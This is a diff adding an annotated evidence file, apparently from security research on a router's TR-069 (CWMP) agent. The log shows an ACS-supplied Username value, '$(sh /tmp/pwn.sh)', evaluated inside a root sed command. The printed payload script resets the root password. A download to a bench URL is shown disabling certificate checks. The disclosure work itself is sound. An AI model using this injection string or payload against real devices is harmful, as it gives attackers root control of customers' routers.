@@ -1,0 +1,35 @@
+# evidence/02-device-cwmp-log.txt
+# Verbatim device-side log (/tmp/jioCwmpcLog) from the same session, 2026-12-11.
+# The injection command (production code) and the kill-switch arm.
+
+2026-12-11 11:24:49 LOG_INFO ManagementServer.c :86:
+  setManagementServer_Username cmd  =
+    sed -i "s/<acsUser>[UNIT-SERIAL-REDACTED]</<acsUser>$(sh /tmp/pwn.sh)</g"
+    /etc/cpestate-default.xml;sync ,cmd_result =
+
+#  ^ The ACS-supplied Username value is interpolated UNESCAPED into this root
+#    shell command. The $(...) is evaluated by the shell that runs the sed:
+#    /tmp/pwn.sh executed as root (password change + marker).
+#  ^ The production sed pattern targets the unit's factory serial as the
+#    default <acsUser> value; the serial is redacted here (and in every
+#    other capture in this repository) so the research cannot be tied to
+#    a specific retail unit. Nothing else in the line is altered.
+
+2026-12-11 11:24:50 LOG_DEBUG transfer.c :898: Code calling xfrConnected() from startTransfer()
+2026-12-11 11:24:50 LOG_DEBUG transfer.c :772: xfrConnected() set eDownload_status=1
+2026-12-11 11:24:50 LOG_DEBUG transfer.c :773: Code calling getXferResponse() from xfrConnected()
+
+#  ^ The Download response from the same CWMP session: the agent connected to
+#    the transfer URL (http://192.168.31.1:9999/f.img) in-session, which set
+#    the kill-switch flag. From this point proto_CheckCertificate() skips ALL
+#    certificate verification for the process lifetime.
+
+# The staged payload (/tmp/pwn.sh, uploaded over the authorized bench
+# channel before the session):
+#
+#   #!/bin/sh
+#   (echo JioRoot2026; echo JioRoot2026) | passwd root
+#   touch /tmp/TR069_ONLY_VIA_CWMP
+#
+# The Username value stays 16 characters ("$(sh /tmp/pwn.sh)") because the
+# parameter rejects long values (findings/01).
